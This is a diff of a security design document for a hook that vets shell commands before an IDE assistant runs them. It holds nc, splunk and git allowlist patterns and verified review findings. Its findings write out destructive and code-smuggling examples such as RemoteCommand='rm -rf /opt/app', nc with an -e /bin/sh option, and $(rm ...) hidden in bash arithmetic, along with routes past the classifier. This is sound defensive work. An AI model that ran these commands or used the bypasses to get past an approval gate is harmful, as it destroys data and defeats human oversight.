 The existing curl rules stay in place; only the two shown are added. In the existing git entry, the rule { "param": ["--output"], "match": "present", "decision": "strictness_gated" } is replaced by the write_path rule shown, and the --ext-diff rule is added. Both have no "subcommand", so they cover git log, git diff and git show alike ("git show --output=" also writes a file, verified; review v2 bonus). ssh-keygen is a read_only tier entry, not a parameter rule: a parameter rule yields Tier param_rule, which the stdin gate does not certify, so "... | ssh-keygen -lf -" would still ask (review B18).
@@ -961,14 +958,14 @@ Patterns P1 and P2 (review v2 V2-M1), shown as plain regular expressions in piec
 ```text
 P1 (nc port check):
   nc(?=.{0,300}?[ ]-[nuv46]{0,4}z)
-  (?:[:][ ]-[nuvz46]{1,6}[ ][ ]-w[ ]?[0-9]{1,4}){1,6}
-  [ ](?![-])[A-Za-z0-9._-]{1,253}
-  (?:[ ][0-9]{1,5}(?:[:\-][0-9]{1,5})?){1,8}\z
+  (?:[ ]-[nuvz46]{1,6}|[ ]-w[ ]?[0-9]{1,4}){1,6}
+  [ ](?!-)[A-Za-z0-9._:-]{1,253}
+  (?:[ ][0-9]{1,5}(?:-[0-9]{1,5})?){1,8}\z
 
 P2 (splunk btool list):
   splunk btool [A-Za-z0-9_]{1,64} list
-  (?:[:][ ]--debug[ ]|[ ]--app=[A-Za-z0-9_-]{1,64}|
-  [ ]--user=[A-Za-z0-9_-]{1,64}|[ ](?![-])[A-Za-z0-9_.:/-]{1,128}){0,4}\z
+  (?:[ ]--debug|[ ]--app=[A-Za-z0-9_.-]{1,64}|
+  [ ]--user=[A-Za-z0-9_.-]{1,64}|[ ](?!-)[A-Za-z0-9_:./-]{1,128}){0,4}\z
 ```
 
 Checked against the loader's own pattern conversion (2026-12-21):
@@ -982,7 +979,7 @@ splunk btool inputs list monitor:///var/log --debug -> match
 splunk restart                        -> no       splunk btool outputs check    -> no
 ```
 
-Pattern pitfall (found while checking review v2 V2-M1): Load-Config anchors every tier pattern at the start only and turns each "(?!...)" that does not follow "[ ]", "[ ]" or "" into ".". An allowlist pattern therefore ends with \z and never uses "*" as a quantifier; it uses {0,n} or {1,n} instead, as the nc and splunk patterns above do. Linux and CLI_Tools patterns are case-sensitive (only PowerShell patterns ignore case), so "nc -Z" does not match P1.
+Pattern pitfall (found while checking review v2 V2-M1): Load-Config anchors every tier pattern at the start only and turns each "*" that does not follow ".", "*" or "\" into ".*". An allowlist pattern therefore ends with \z and never uses "*" as a quantifier; it uses {0,n} or {1,n} instead, as the nc and splunk patterns above do. Linux and CLI_Tools patterns are case-sensitive (only PowerShell patterns ignore case), so "nc -Z" does not match P1.
 
 #### 8.9.1 Parameter parsing for parameter_commands (review v2 V2-B1)
 
@@ -990,8 +987,8 @@ Get-ShellParameterMap (Resolver.ps1) is shared by both classifiers. Verified on 
 
 1. Whole-word options: before a single-dash word is split into one-letter flags, the word (or its part before "=") is looked up in the parameters named by the entry's rules. A match is recorded as that whole parameter (find -delete, -exec, -fprint). Words that no rule names are split as today, so existing entries keep their behaviour.
 
-2. "--": an entry with "double_dash_ends_options": false (find) keeps scanning after "--". GNU find only reads "--" before the start folders; its predicates after the folders still run ("find /tmp - dd/sub -delete" deleted the folder, verified).
-3. "/" words: a word starting with "/" is treated as a DOS-style option only when the entry names at least one "/-style parameter. Otherwise it is an operand or an option value, so POSIX paths such as /opt/app are no longer recorded as options and value-taking options accept them (verified on HEAD: "find /opt/app -delete" records "/opt/app" as an option).
+2. "--": an entry with "double_dash_ends_options": false (find) keeps scanning after "--". GNU find only reads "--" before the start folders; its predicates after the folders still run ("find -- dd/sub -delete" deleted the folder, verified).
+3. "/" words: a word starting with "/" is treated as a DOS-style option only when the entry names at least one "/"-style parameter. Otherwise it is an operand or an option value, so POSIX paths such as /opt/app are no longer recorded as options and value-taking options accept them (verified on HEAD: "find /opt/app -delete" records "/opt/app" as an option).
 4. AST input passes the exact argument list (-Argv) instead of the canonical text, so the parameter map is never built from a second tokenization.
 
 Validation rules (mirroring script_drilldown and safe_expressions.python):
@@ -1031,7 +1028,7 @@ Validation rules (mirroring script_drilldown and safe_expressions.python):
 }
 ```
 
-2. The text log adds a DIFF line on every disagreement.
+2. The text log adds a DIFF line on every disagreement:
 
 ```text
 2026-12-22 10:15:03 [ALLOW] ssh web1 "ls /x 2>/dev/null"
@@ -1275,7 +1272,7 @@ A parser cannot know what an option means. S6 adds these rules (Section 8.9 show
 4. modifying rules: curl -K and --config; git --ext-diff (log, diff and show).
 5. denied environment variables, new: PAGER, BASH_ENV, ENV, PROMPT_COMMAND, PS4 and CDPATH (Section 8.4.8 item 4). Already built in today and kept: PATH, LD_PRELOAD, LD_LIBRARY_PATH, GIT_PAGER, GIT_SSH_COMMAND (review B18).
 6. git -c core.pager=... already asks today (regex_outside allowlist); it becomes a non-regression pin, not a red test (review B18).
-7. ls stays strictness_gated (a policy choice).
+7. ln stays strictness_gated (a policy choice).
 8. Read-only registry entries for diagnostics that still ask today. ssh-keygen fingerprint listing is a CLI_Tools.read_only tier entry so the stdin gate can certify it (review B18). nc and splunk use the allowlist patterns P1 and P2 of Section 8.9 (review v2 V2-M1):
 
 ```bash
@@ -1337,7 +1334,7 @@ Every finding of bash-ast-linux-parsing-review.md was re-checked independently: 
 
 ### 17.3 Additional findings during verification
 
-1. ssh -o RemoteCommand='rm -rf /opt/app' web1 runs a remote command with no positional command (verified with ssh -G). Under revision 1 it would have been allowed as "ssh with no remote command". Fixed in D-9 item 7.
+1. ssh -o RemoteCommand="rm -rf /opt/app" web1 runs a remote command with no positional command (verified with ssh -G). Under revision 1 it would have been allowed as "ssh with no remote command". Fixed in D-9 item 7.
 
 2. read PATH, mapfile and declare -n (name reference) also overwrite protected variables (verified in bash). Fixed in Section 8.4.2.
 3. -o:ProxyCommand="calc.exe" reaches the program as the single argument "-o:ProxyCommand=calc.exe". Recorded in Section 8.6 item 4.
@@ -1347,9 +1344,9 @@ Every finding of bash-ast-linux-parsing-review.md was re-checked independently: 
 Every finding of bash-ast-linux-parsing-review-v2.md was re-checked: against Resolver.ps1 and ConfigLoader.ps1 on HEAD, by running the current hook functions, in Git Bash 5.2 with a marker that only appears when hidden code really runs, with Windows OpenSSH 9.5p2 and Git Bash OpenSSH 9.7p1, and against the test suites.
 
 1. V2-B1 -- valid; all three points reproduced. "find /opt/app -delete" records the flags -d -e -l -e -t -e and is allowed by the entry default; nothing after "--" is scanned although GNU find still runs predicates there ("find -- dd/sub -delete" deleted the folder); a write_path rule without "decision" would never be evaluated. Found during verification: "/opt/app" is recorded as a DOS-style option. Fixed in D-8 item 4, Sections 8.9.1, 9.3 item 4 and 15 items 1 and 2. The "git show" bonus is adopted (verified that git show --output writes a file).
-2. V2-B2 -- valid, and wider than reported. All five cases run hidden code. So do [ X -eq 0 ]], ((X)), $((x)), $[x], let, ${!x}, ${v:x}, typeset -i, for (()) over a variable, read NAME, unset on an existing array, mapfile -C and PS4 with set -x. A first probe also reported test -eq, printf %d, shift and sleep, but those were false positives (the error message echoed the payload); re-checked with a runtime-only marker, they do not run code. Fixed in Section 8.4.8, with the arithmetic_values switch chosen by the user (Section 14 item 10).
+2. V2-B2 -- valid, and wider than reported. All five cases run hidden code. So do [[ X -eq 0 ]], ((X)), $((x)), $[x], let, ${!x}, ${a[x]}, ${v:x}, a[x]=, typeset -i, for (()) over a variable, read NAME, unset on an existing array, mapfile -C and PS4 with set -x. A first probe also reported test -eq, printf %d, shift and sleep, but those were false positives (the error message echoed the payload); re-checked with a runtime-only marker, they do not run code. Fixed in Section 8.4.8, with the arithmetic_values switch chosen by the user (Section 14 item 10).
 3. V2-B3 -- valid in effect, wrong premise, and the proposed fix would misjudge Windows. Windows OpenSSH runs ProxyCommand with NO shell (verified: a cmd built-in fails with CreateProcessW error 2; single quotes split words; >, && and %VAR% reach the program literally). Git Bash's ssh runs it with $SHELL -c (verified: a redirect worked). Parsing the Windows value as bash, as the review proposes, would treat 'a b' as one word where the program receives two. The dos_cmd false allows quoted by the review were reproduced. Fixed in D-9 item 6.
-4. V2-B4 -- valid; the proposed fix is still too wide. sort -o - and find -fprint - create a file named "-" (verified); only curl -o - writes to standard output (verified). Fixed with the rule key "dash_is_stdout" (D-8 items 2 and 3, Sections 8.4.3 and 9.3 item 3). Found during verification NUL is a discard device only on Windows, so it now counts only for local Windows paths.
+4. V2-B4 -- valid; the proposed fix is still too wide. sort -o - and find -fprint - create a file named "-" (verified); only curl -o - writes to standard output (verified). Fixed with the rule key "dash_is_stdout" (D-8 items 2 and 3, Sections 8.4.3 and 9.3 item 3). Found during verification: NUL is a discard device only on Windows, so it now counts only for local Windows paths.
 5. V2-B5 -- valid (no pwd in any config tier). Fixed in Section 8.4.7 item 2 and Section 15 item 9.
 6. V2-B6 -- valid: LlmED-L5 needs the -Exclude value skipped. Fixed in D-10 item 4 and Section 9.3 item 2; no existing test expects allow for rm with a glob or a bare name, or combines cd with rm, so the legacy change breaks no case. Found during verification: the review's fix alone would turn "cd /etc && rm passwd" into an allow, and with the live config HEAD already allows "cd /etc && rm ./passwd" and "cd /etc && rm passwd.txt" (the delete is resolved against this PC's folder). D-10 item 4 b) closes all three. At S7 the case gets ide="Copilot" (Section 8.12.5 item 4).
 7. V2-M1 -- all three points valid. HEAD's Load-Config ignores the unknown top-level bash_ast key (verified by loading a pinned fixture), so S0 checks the raw block and S1 checks the compiled one (spec). S3.7 gets its environment line (spec). nc and splunk get allowlist patterns P1 and P2 in Section 8.9. The review's suggested nc pattern is not used: tested, it allows clustered options and unlisted exec options ("nc -zv -ve /bin/sh h 1", "nc -zv -le h 1", "nc -zv h 80 --lua-exec x.lua" all match), so P1 lists the allowed options instead of the forbidden ones.
@@ -1358,8 +1355,8 @@ Every finding of bash-ast-linux-parsing-review-v2.md was re-checked: against Res
 
 Every finding of bash-ast-linux-parsing-review-v3.md was re-checked by parsing the samples with tree-sitter-bash 0.25.1 (the pinned Python binding), against prototype/bash_ast.py, in Git Bash 5.2 with the runtime-only marker, and with Windows OpenSSH 9.5p2. The hook log of 2026-12-21 (c:\temp\logs\prehook\2026-12-21.copilot.log, 176 calls) was checked as well: every Git Bash and ssh probe of this review cycle, including the reviewer's ${CDPATH:=/c} probe, was asked by the current hook, and no allowed call carried bash text, so it adds no new case.
 
-1. V3-1 -- valid. (( 'a[$(rm -rf /x)]' )) is one raw_string inside a compound_statement whose first child is "("; there is no rm node. The double quoted form does contain a command_substitution. Rule 2 b of Section 8.4.8 still asks for both. Fixed in Section 8.2 field rule 1 and spec BA-S1-43 (split into a single-quoted and a double-quoted case).
-2. V3-2 -- valid. The prototype emits only "[" or "[[" for a test_command, so [ -v 'a[...]]' ] and [[ -v ... ]] hid their names. Fixed with the test_names field (Section 8.2 field rule 10, Section 8.4.8 rule 1). Found during verification: tree-sitter-bash reads [ -v x -a -R y ] as -v applied to "x -a -R y"; such an operand is reported with static false and asks.
+1. V3-1 -- valid. (( 'a[$(rm -rf /x)]' )) is one raw_string inside a compound_statement whose first child is "(("; there is no rm node. The double quoted form does contain a command_substitution. Rule 2 b of Section 8.4.8 still asks for both. Fixed in Section 8.2 field rule 1 and spec BA-S1-43 (split into a single-quoted and a double-quoted case).
+2. V3-2 -- valid. The prototype emits only "[" or "[[" for a test_command, so [ -v 'a[...]' ] and [[ -v ... ]] hid their names. Fixed with the test_names field (Section 8.2 field rule 10, Section 8.4.8 rule 1). Found during verification: tree-sitter-bash reads [ -v x -a -R y ] as -v applied to "x -a -R y"; such an operand is reported with static false and asks.
 3. V3-3 -- valid, all three points. a) ${CDPATH:=/} and ${CDPATH=/} assign CDPATH (verified). Fixed in Section 8.2 field rule 6 and Section 8.4.2 item 1. b) printf -v, read, ${x:=...}, a "for x in" word and mapfile each carry hidden code into a later $((x)) (verified). The strict rule only looked at plain assignments, so "x=1; printf -v x '...'; echo $((x))" would have passed. Fixed in Section 8.4.8 rule 2 c, which now lists every kind of write. The review's choice (these writes are untrusted in both settings) is adopted: read, mapfile and getopts already ask as unknown commands, and printf with run-time arguments already asks as a dynamic argument, so it costs no allow. c) Windows ProxyCommand program names are normalised before the shell check, and %p and %r get defaults. Fixed in D-9 item 6 b and d. Found during verification: a .bat or .cmd program runs through cmd.exe, so & splits the line again (verified with a harmless batch file); such programs ask.
 4. Found during verification: assigning text to RANDOM, SRANDOM, OPTIND or HISTCMD runs hidden code at assignment time, because bash evaluates their values as arithmetic (verified; SECONDS, LINENO, COLUMNS and the other specials checked do not). Fixed in Section 8.4.8 rule 2.
-5. Found during verification: a parser divergence. Inside double quotes, "${u:-'$(cmd)'}" (also -, :=, =, :+ and +) runs cmd in bash, while tree-sitter-bash shows the quoted part as plain text, so the AST classifier would have allowed "echo "${u:-'rm -rf /opt/app'}"" (echo is in dynamic_args_safe). Added as grammar gap G6 with a fail-closed guard (Section 8.3).
+5. Found during verification: a parser divergence. Inside double quotes, "${u:-'$(cmd)'}" (also -, :=, =, :+ and +) runs cmd in bash, while tree-sitter-bash shows the quoted part as plain text, so the AST classifier would have allowed "echo "{u:-'(rm -rf /opt/app)'}"" (echo is in dynamic_args_safe). Added as grammar gap G6 with a fail-closed guard (Section 8.3).
